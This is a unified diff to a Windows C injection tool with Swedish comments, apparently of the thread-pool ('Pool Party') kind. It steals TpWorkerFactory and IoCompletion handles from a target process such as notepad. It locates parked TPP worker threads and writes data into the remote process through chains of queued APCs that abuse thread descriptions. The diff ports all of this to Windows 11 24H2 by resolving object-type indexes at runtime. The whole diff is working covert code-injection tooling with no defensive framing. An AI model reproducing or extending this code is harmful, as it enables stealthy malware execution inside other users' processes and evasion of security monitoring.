@@ -71,6 +71,26 @@ typedef struct _THREAD_BASIC_INFORMATION {
     LONG        BasePriority;
 } THREAD_BASIC_INFORMATION, *PTHREAD_BASIC_INFORMATION;
 
+// SystemProcessInformation (klass 5) — minimala x64-layouter (speglar
+// referensens Structures.h); ThreadInfos borjar pa +0x100.
+#define LT_SPI_THREADS_OFFSET              0x100
+#define LT_ThreadStateWaiting              5
+#define LT_WaitReasonWrQueue               15
+
+typedef struct _LT_SYSTEM_THREAD_INFORMATION {
+    LARGE_INTEGER   KernelTime;
+    LARGE_INTEGER   UserTime;
+    LARGE_INTEGER   CreateTime;
+    ULONG           WaitTime;
+    PVOID           StartAddress;
+    CLIENT_ID       ClientId;
+    LONG            Priority;
+    LONG            BasePriority;
+    ULONG           ContextSwitches;
+    ULONG           ThreadState;
+    ULONG           WaitReason;
+} LT_SYSTEM_THREAD_INFORMATION, *PLT_SYSTEM_THREAD_INFORMATION;
+
 // ---------------------------------------------------------------------------
 // Restore-stubb + emitterare
 // ---------------------------------------------------------------------------
@@ -108,23 +128,26 @@ VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOID pTpDi
 // ---------------------------------------------------------------------------
 static PVOID AllocHeap(IN SIZE_T cbSize)
 {
-    return g_Api.pHeapAlloc(g_Api.pGetProcessHeap(), HEAP_ZERO_MEMORY, cbSize);
+    return g_Api.pRtlAllocateHeap(g_Api.pGetProcessHeap(), HEAP_ZERO_MEMORY, cbSize);
 }
 
 static VOID FreeHeap(IN PVOID pMem)
 {
     if (pMem)
-        g_Api.pHeapFree(g_Api.pGetProcessHeap(), 0, pMem);
+        g_Api.pRtlFreeHeap(g_Api.pGetProcessHeap(), 0, pMem);
 }
 
-// NtQuerySystemInformation-toruskörning: väx bufferten tillar den passar
-static BOOL RunNtQuerySystemInformation(IN SYSTEM_INFORMATION_CLASS InfoClass, OUT PVOID* ppBuffer)
+// NtQuerySystemInformation-toruskörning: väx bufferten tillar den passar;
+// *puBytes far de faktiskt anvanda bufferbytes (for stegberakning)
+static BOOL RunNtQuerySystemInformation(IN SYSTEM_INFORMATION_CLASS InfoClass,
+                                        OUT PVOID* ppBuffer, OUT ULONG* puBytes)
 {
     PVOID    pBuffer = NULL;
     ULONG    uSize   = 0;
     NTSTATUS ntStatus;
 
     *ppBuffer = NULL;
+    *puBytes  = 0;
 
     ntStatus = g_Api.pNtQuerySystemInformation(InfoClass, NULL, 0, &uSize);
     if (!NT_SUCCESS(ntStatus) && ntStatus != STATUS_INFO_LENGTH_MISMATCH)
@@ -154,34 +177,74 @@ static BOOL RunNtQuerySystemInformation(IN SYSTEM_INFORMATION_CLASS InfoClass, O
     }
 
     *ppBuffer = pBuffer;
+    *puBytes  = uSize;
     return TRUE;
 }
 
 // ---------------------------------------------------------------------------
 // Handle-stöld: duplicera första handlen av given typ ur target-processen
-// (TpWorkerFactory ger TP_POOL:ens VA; IoCompletion ger triggern)
+// (TpWorkerFactory ger TP_POOL:ens VA; IoCompletion ger triggern).
+//
+// Postformatet fran NtQuerySystemInformation(SystemExtendedHandleInformation)
+// ar build-beroende: klassisk x64-post = 40 bytes (objektpekar + pid + handle),
+// medan Win11 24H2+ returnerar en komprimerad 20-bytes-post utan objektpekare.
+// Stegstorleken beraknas ur bufferstorleken och falt-offsets valjs darefter —
+// det ar därför vi INTE hardkodar 0x23/0x28 som referensen gor.
 // ---------------------------------------------------------------------------
 static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles,
+                                     IN ULONG uBufferBytes,
                                      IN DWORD dwTargetPid, IN HANDLE hProcess,
                                      IN USHORT usTypeIndex)
 {
-    HANDLE hStolen = NULL;
+    HANDLE    hStolen = NULL;
+    ULONG     uStride = 40;
     ULONG_PTR i;
 
-    if (!pHandles || !hProcess || !dwTargetPid)
+    if (!pHandles || !hProcess || !dwTargetPid || !pHandles->NumberOfHandles)
         return NULL;
+
+    uStride = 40;
+    if (pHandles->NumberOfHandles)
+    {
+        // 24H2+: 8-byte-huvud + 24-byte-poster; klassiskt: 16 + 40.
+        ULONG uN = (ULONG)pHandles->NumberOfHandles;
+
+        if ((uBufferBytes - 8) / uN * uN + 8 == uBufferBytes &&
+            (uBufferBytes - 8) / uN >= 20)
+            uStride = (uBufferBytes - 8) / uN;
+        else if ((uBufferBytes - 16) / uN * uN + 16 == uBufferBytes &&
+                 (uBufferBytes - 16) / uN >= 32)
+            uStride = (uBufferBytes - 16) / uN;
+    }
 
     for (i = 0; i < pHandles->NumberOfHandles; i++)
     {
-        PSYSTEM_HANDLE_TABLE_ENTRY_INFO_EX pEntry = &pHandles->Handles[i];
+        PBYTE     pEntry  = (PBYTE)pHandles->Handles + i * uStride;
+        ULONG     uPid;
+        USHORT    usIdx;
+        ULONG_PTR uHandle;
 
-        if ((DWORD)(ULONG_PTR)pEntry->UniqueProcessId != dwTargetPid)
-            continue;
-        if (pEntry->ObjectTypeIndex != usTypeIndex)
+        if (uStride >= 32)
+        {
+            // Klassisk 40-bytes-post
+            uPid    = *(ULONG*)(pEntry + 8);
+            usIdx   = *(USHORT*)(pEntry + 0x1E);
+            uHandle = *(ULONG_PTR*)(pEntry + 0x10);
+        }
+        else
+        {
+            // 24H2+ 24-byte-post: pid@+0x00, typ@+0x04, handleindex@+0x06
+            // (handlevarde = index * 4); GrantedAccess ligger vid +0x10.
+            uPid    = *(ULONG*)(pEntry + 0);
+            usIdx   = *(USHORT*)(pEntry + 4);
+            uHandle = (ULONG_PTR)(*(USHORT*)(pEntry + 6)) * sizeof(ULONG);
+        }
+
+        if (uPid != dwTargetPid || usIdx != usTypeIndex)
             continue;
 
         if (NT_SUCCESS(g_Api.pNtDuplicateObject(hProcess,
-                (HANDLE)(ULONG_PTR)pEntry->HandleValue,
+                (HANDLE)(ULONG_PTR)uHandle,
                 LT_NtCurrentProcess(), &hStolen, 0, 0, DUPLICATE_SAME_ACCESS)) && hStolen)
             return hStolen;
 
@@ -244,6 +307,104 @@ static BOOL NamesEqualIW(IN PCWSTR pwszA, IN PCWSTR pwszB)
     return *pwszA == *pwszB;
 }
 
+// ---------------------------------------------------------------------------
+// Objekttypindex resolv by-namn: NtQueryObject(ObjectTypesInformation)
+// returnerar [ULONG antal][OBJECT_TYPE_INFORMATION-poster ...], varje post =
+// UNICODE_STRING TypeName + 12 ULONG-statistik (64 bytes) med namnet inline.
+// Postens 0-baserade position i genomloopningen ar handletabellens
+// ObjectTypeIndex. Detta ersatter referensens hardkoda 0x23/0x28 som
+// bara galler vissa Win10/11-byggen.
+// ---------------------------------------------------------------------------
+static BOOL ResolveTypeIndexByName(IN PCWSTR pwszTypeName, OUT USHORT* pusIndex)
+{
+    ULONG  uNeed = 0;
+    NTSTATUS ntStatus;
+    PVOID  pBuffer = NULL;
+    PUCHAR pEntry;
+    PUCHAR pEnd;
+    ULONG  uPos = 0;
+
+    *pusIndex = 0;
+
+    // Sizing-anropet returnerar STATUS_INFO_LENGTH_MISMATCH (forvantat);
+    // forsta need kan vara liten (bara huvudet) — vax tills det passar.
+    ntStatus = g_Api.pNtQueryObject(NULL, LT_ObjectTypesInformation, NULL, 0, &uNeed);
+    if (!uNeed || (!NT_SUCCESS(ntStatus) && ntStatus != STATUS_INFO_LENGTH_MISMATCH))
+        return FALSE;
+
+    for (;;)
+    {
+        pBuffer = AllocHeap(uNeed);
+        if (!pBuffer)
+            return FALSE;
+
+        ntStatus = g_Api.pNtQueryObject(NULL, LT_ObjectTypesInformation, pBuffer, uNeed, &uNeed);
+        if (ntStatus != STATUS_INFO_LENGTH_MISMATCH)
+            break;
+
+        FreeHeap(pBuffer);
+        uNeed *= 2;
+    }
+
+    if (!NT_SUCCESS(ntStatus))
+    {
+        FreeHeap(pBuffer);
+        return FALSE;
+    }
+
+    // Buffert: [ULONG NumberOfTypes][pad][poster ...]. Poster ar 8-alignade
+    // med VARIABEL storlek (namnpoolen ligger inline), sa exakt stegmatte
+    // ar omoglig — istallet skannar vi 8-byte-steg och godkanner kandidater
+    // som ser ut som en post: UNICODE_STRING med jamn Length >= 6,
+    // MaximumLength >= Length, Buffer pekare inne i bufferten och
+    // utskrivbart wide-namn. Positionen räknas per godkand post.
+    //
+    // Indexmappningen: listan borjar vid typindex 2 (0/1 ar reserverade),
+    // alltså index = position + 2. Verifierat: pos0 = L"Type" (2),
+    // pos1 = L"Directory" (3), pos2 = L"SymbolicLink" (4).
+    pEntry = (PUCHAR)pBuffer + 8;
+    pEnd   = (PUCHAR)pBuffer + uNeed;
+    uPos   = 2;
+
+    while (pEntry + sizeof(UNICODE_STRING) <= pEnd)
+    {
+        PUNICODE_STRING pName = (PUNICODE_STRING)pEntry;
+
+        if (pName->Length >= 6 && pName->Length <= 256 &&
+            pName->Length % 2 == 0 &&
+            pName->MaximumLength >= pName->Length &&
+            (PBYTE)pName->Buffer >= (PBYTE)pBuffer &&
+            (PBYTE)pName->Buffer + pName->Length <= pEnd)
+        {
+            BOOL bPrintable = TRUE;
+
+            for (USHORT k = 0; k + 1 < pName->Length; k += 2)
+            {
+                WCHAR w = pName->Buffer[k / 2];
+
+                if (w < L' ' || w > 0x7E) { bPrintable = FALSE; break; }
+            }
+
+            if (bPrintable)
+            {
+                if (NamesEqualIW(pName->Buffer, pwszTypeName))
+                {
+                    *pusIndex = (USHORT)uPos;
+                    FreeHeap(pBuffer);
+                    return TRUE;
+                }
+
+                uPos++;
+            }
+        }
+
+        pEntry += sizeof(ULONG_PTR);
+    }
+
+    FreeHeap(pBuffer);
+    return FALSE;
+}
+
 static BOOL FindProcessIdByNameA(IN PCSTR pszProcessName, OUT PDWORD pdwPid)
 {
     HANDLE           hSnap = INVALID_HANDLE_VALUE;
@@ -278,47 +439,73 @@ static BOOL FindProcessIdByNameA(IN PCSTR pszProcessName, OUT PDWORD pdwPid)
     return bFound;
 }
 
-// Första parkade tråden i target som verifieras som TPP-worker
+// Valjer en parkad TPP-worker-trad: tradden maste vanta i karns-kon med
+// ThreadState == Waiting && WaitReason == WrQueue (alertable — annars
+// draineras aldrig TNC:s APC-kedjor) och vara en riktig TppWorkerThread
+// (IsThreadTppWorker). Samma kriterier som referensens malsokning.
 static BOOL FindTppWorkerTid(IN DWORD dwPid, IN PVOID pStartRoutine, OUT PDWORD pdwTid)
 {
-    HANDLE            hSnap   = INVALID_HANDLE_VALUE;
-    HANDLE            hThread = NULL;
-    THREADENTRY32     te      = { 0 };
-    OBJECT_ATTRIBUTES ObjAttr;
-    CLIENT_ID         ClientId;
-    BOOL              bFound  = FALSE;
+    PVOID   pProcInfo = NULL;
+    ULONG   uBytes    = 0;
+    PBYTE   pProc;
+    BOOL    bFound    = FALSE;
 
     *pdwTid = 0;
 
-    hSnap = g_Api.pCreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
-    if (hSnap == INVALID_HANDLE_VALUE)
+    if (!RunNtQuerySystemInformation(LT_SystemProcessInformation, &pProcInfo, &uBytes))
         return FALSE;
 
-    te.dwSize = sizeof(te);
-    if (g_Api.pThread32First(hSnap, &te))
+    pProc = (PBYTE)pProcInfo;
+
+    for (;;)
     {
-        do {
-            if (te.th32OwnerProcessID != dwPid)
-                continue;
+        ULONG     uNext    = *(ULONG*)(pProc + 0);
+        ULONG     uThreads = *(ULONG*)(pProc + 4);
+        ULONG_PTR uProcPid = *(ULONG_PTR*)(pProc + 0x50);
 
-            LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
-            ClientId.UniqueProcess = NULL;
-            ClientId.UniqueThread  = (HANDLE)(ULONG_PTR)te.th32ThreadID;
+        if (uProcPid == dwPid)
+        {
+            PLT_SYSTEM_THREAD_INFORMATION pThread =
+                (PLT_SYSTEM_THREAD_INFORMATION)(pProc + LT_SPI_THREADS_OFFSET);
 
-            if (!NT_SUCCESS(g_Api.pNtOpenThread(&hThread, THREAD_ALL_ACCESS, &ObjAttr, &ClientId)) || !hThread)
-                continue;
-
-            if (IsThreadTppWorker(hThread, pStartRoutine))
+            for (ULONG t = 0; t < uThreads && !bFound; t++)
             {
-                *pdwTid = te.th32ThreadID;
-                bFound  = TRUE;
+                OBJECT_ATTRIBUTES ObjAttr;
+                CLIENT_ID         ClientId;
+                HANDLE            hThread = NULL;
+
+                if (pThread[t].ThreadState != LT_ThreadStateWaiting ||
+                    pThread[t].WaitReason != LT_WaitReasonWrQueue)
+                    continue;
+
+                LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
+                ClientId.UniqueProcess = NULL;
+                ClientId.UniqueThread  = pThread[t].ClientId.UniqueThread;
+
+                if (!NT_SUCCESS(g_Api.pNtOpenThread(&hThread, THREAD_ALL_ACCESS,
+                        &ObjAttr, &ClientId)) || !hThread)
+                    continue;
+
+                if (IsThreadTppWorker(hThread, pStartRoutine))
+                {
+                    *pdwTid = (DWORD)(ULONG_PTR)ClientId.UniqueThread;
+                    bFound  = TRUE;
+                }
+
+                g_Api.pNtClose(hThread);
             }
 
-            g_Api.pNtClose(hThread);
-        } while (!bFound && g_Api.pThread32Next(hSnap, &te));
+            if (bFound)
+                break;
+        }
+
+        if (uNext == 0)
+            break;
+
+        pProc += uNext;
     }
 
-    g_Api.pNtClose(hSnap);
+    FreeHeap(pProcInfo);
     return bFound;
 }
 
@@ -444,8 +631,7 @@ BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
     PBYTE                      pPadding      = NULL;
     PVOID                      pScratchSlot  = NULL;
     PVOID                      pHeapInTgt    = NULL;
-    HANDLE                     hLocalEvent   = NULL;
-    HANDLE                     hRemoteEvent  = NULL;
+    HANDLE                     hSleeper      = NULL;
     BOOL                       bResult       = FALSE;
 
     if (!hProcess || !hThread || !pDst || !pbData || !cbLen)
@@ -459,17 +645,15 @@ BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
 
     pScratchSlot = (PVOID)((ULONG_PTR)Tbi.TebBaseAddress + OFF_TEB_TLS_SLOT_63);
 
-    // Synk-event: skapas lokalt, dupliceras in i target så att in-target
-    // NtSetEvent-APC:n kan signalera att heappekaren har landat.
+    // Sleeper-event: ren 100 ms-väntan. 24H2-anpassning: notepads parkade
+    // worker drainerar user-APC:n först vid NtAlertThread, och event-
+    // signalering över duplicerade handles visade sig opålitlig — synkningen
+    // sker därför via pollning av scratch-sloten istället för NtSetEvent.
     LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
 
-    if (!NT_SUCCESS(g_Api.pNtCreateEvent(&hLocalEvent, EVENT_ALL_ACCESS, &ObjAttr,
+    if (!NT_SUCCESS(g_Api.pNtCreateEvent(&hSleeper, EVENT_ALL_ACCESS, &ObjAttr,
             LT_EVENT_SYNCHRONIZATION_EVENT, FALSE)))
         return FALSE;
-
-    if (!NT_SUCCESS(g_Api.pNtDuplicateObject(LT_NtCurrentProcess(), hLocalEvent,
-            hProcess, &hRemoteEvent, 0, 0, 0)))
-        goto _END;
 
     while (uOffset < cbLen)
     {
@@ -495,8 +679,8 @@ BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
         if (!NT_SUCCESS(ntStatus))
             goto _END;
 
-        // 2. APC-kedja (FIFO): nolla sloten -> GetThreadDescription tappar
-        //    heappekaren -> NtSetEvent signalerar oss.
+        // 2. APC-kedja: nolla sloten -> GetThreadDescription tappar
+        //    heappekaren i sloten
         if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
                 (LT_PS_APC_ROUTINE)g_Api.pRtlFillMemory,
                 pScratchSlot, (PVOID)(ULONG_PTR)sizeof(PVOID), (PVOID)(ULONG_PTR)0)))
@@ -507,30 +691,35 @@ BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
                 (PVOID)LT_NtCurrentThread(), pScratchSlot, NULL)))
             goto _END;
 
-        if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
-                (LT_PS_APC_ROUTINE)g_Api.pNtSetEvent,
-                hRemoteEvent, NULL, NULL)))
+        // 3. Väck tråden (24H2: parkad worker drainerar APCs vid vakenblivning)
+        g_Api.pNtAlertThread(hThread);
+
+        // 4. Polla scratch tills heappekaren landat (max ~5 s)
+        pHeapInTgt = NULL;
+        for (ULONG uPoll = 0; uPoll < 50; uPoll++)
+        {
+            liTimeout.QuadPart = -(10000 * 100);   // 100 ms
+
+            g_Api.pNtWaitForSingleObject(hSleeper, FALSE, &liTimeout);
+
+            if (NT_SUCCESS(g_Api.pNtReadVirtualMemory(hProcess, pScratchSlot,
+                    &pHeapInTgt, (ULONG)sizeof(PVOID), &uRead)) &&
+                uRead == sizeof(PVOID) && pHeapInTgt)
+                break;
+
+            pHeapInTgt = NULL;
+        }
+
+        if (!pHeapInTgt)
             goto _END;
 
-        // 3. Vänta på signalen, läs tillbaka heappekaren ur sloten
-        liTimeout.QuadPart = -((LONGLONG)TNC_WAIT_TIMEOUT_MS * 10000);
-
-        ntStatus = g_Api.pNtWaitForSingleObject(hLocalEvent, FALSE, &liTimeout);
-        if (ntStatus == STATUS_TIMEOUT || !NT_SUCCESS(ntStatus))
-            goto _END;
-
-        if (!NT_SUCCESS(g_Api.pNtReadVirtualMemory(hProcess, pScratchSlot, &pHeapInTgt,
-                (ULONG)sizeof(PVOID), &uRead)) || uRead != sizeof(PVOID) || !pHeapInTgt)
-            goto _END;
-
-        // 4. APC: kopiera chunken från target-heapen till slutdestinationen
+        // 5. APC: kopiera chunken från target-heapen till slutdestinationen
         if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
                 (LT_PS_APC_ROUTINE)g_Api.pRtlMoveMemory,
                 (PVOID)((ULONG_PTR)pDst + uOffset), pHeapInTgt, (PVOID)(ULONG_PTR)uChunk)))
             goto _END;
 
-        // Dränera APC:n innan nästa chunk skriver över trådnamnet
-        g_Api.pNtAlertThread(hThread);
+        g_Api.pNtAlertThread(hThread);          // APC4 dräneras vid vakenblivning
 
         uOffset += uChunk;
     }
@@ -539,11 +728,32 @@ BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
     g_Api.pNtSetInformationThread(hThread, LT_ThreadNameInformation,
                                   &usEmpty, (ULONG)sizeof(UNICODE_STRING));
 
-    bResult = TRUE;
+    // 6. Bekräfta att sista APC4 har körts: de första 8 bytesen av den
+    //    levererade bufferten (= restore-stubbens dataslot) måste ligga i target.
+    g_Api.pNtAlertThread(hThread);
+
+    for (ULONG uPoll = 0; uPoll < 50; uPoll++)
+    {
+        ULONGLONG ullCheck = 0;
+        ULONG     uRead2   = 0;
+
+        liTimeout.QuadPart = -(10000 * 100);
+
+        g_Api.pNtWaitForSingleObject(hSleeper, FALSE, &liTimeout);
+
+        if (NT_SUCCESS(g_Api.pNtReadVirtualMemory(hProcess, pDst, &ullCheck,
+                (ULONG)sizeof(ULONGLONG), &uRead2)) &&
+            uRead2 == sizeof(ULONGLONG) &&
+            ullCheck == *(ULONGLONG*)pbData)
+        {
+            bResult = TRUE;
+            break;
+        }
+    }
 
 _END:
-    if (hLocalEvent)
-        g_Api.pNtClose(hLocalEvent);
+    if (hSleeper)
+        g_Api.pNtClose(hSleeper);
     return bResult;
 }
 
@@ -586,6 +796,9 @@ BOOL FindTpInjectTarget(IN PCSTR pszProcessName, OUT PTP_INJECT_TARGET pTarget)
     PVOID             pStartRoutine = NULL;
     OBJECT_ATTRIBUTES ObjAttr;
     CLIENT_ID         ClientId;
+    ULONG             uCacheBytes   = 0;
+    USHORT            usFactoryIdx  = 0;
+    USHORT            usIoIdx       = 0;
     BOOL              bResult       = FALSE;
 
     g_Api.pRtlFillMemory(pTarget, sizeof(*pTarget), 0);
@@ -602,12 +815,17 @@ BOOL FindTpInjectTarget(IN PCSTR pszProcessName, OUT PTP_INJECT_TARGET pTarget)
             &ObjAttr, &ClientId)) || !pTarget->hProcess)
         goto _END;
 
-    if (!RunNtQuerySystemInformation(LT_SystemExtendedHandleInformation, &pHandleCache))
+    if (!RunNtQuerySystemInformation(LT_SystemExtendedHandleInformation, &pHandleCache, &uCacheBytes))
+        goto _END;
+
+    // Typindex resolv by-namn (24H2+ har forskjutna index jamfort referensen)
+    if (!ResolveTypeIndexByName(L"TpWorkerFactory", &usFactoryIdx) ||
+        !ResolveTypeIndexByName(L"IoCompletion", &usIoIdx))
         goto _END;
 
     // Stjälen TpWorkerFactory-handle för TP_POOL:ens VA
-    if (!(hFactory = StealHandleOfIndexType(pHandleCache, pTarget->dwProcessId,
-            pTarget->hProcess, OB_TYPE_INDEX_TP_WORKER_FACTORY)))
+    if (!(hFactory = StealHandleOfIndexType(pHandleCache, uCacheBytes, pTarget->dwProcessId,
+            pTarget->hProcess, usFactoryIdx)))
         goto _END;
 
     if (!QueryWorkerFactoryStartParameter(hFactory, &pTpPoolVA, &pStartRoutine))
@@ -617,8 +835,8 @@ BOOL FindTpInjectTarget(IN PCSTR pszProcessName, OUT PTP_INJECT_TARGET pTarget)
     hFactory = NULL;
 
     // Stjälen IoCompletion-handle för utlösarpaketet
-    pTarget->hIoCompletion = StealHandleOfIndexType(pHandleCache, pTarget->dwProcessId,
-        pTarget->hProcess, OB_TYPE_INDEX_IO_COMPLETION);
+    pTarget->hIoCompletion = StealHandleOfIndexType(pHandleCache, uCacheBytes, pTarget->dwProcessId,
+        pTarget->hProcess, usIoIdx);
     if (!pTarget->hIoCompletion)
         goto _END;
 
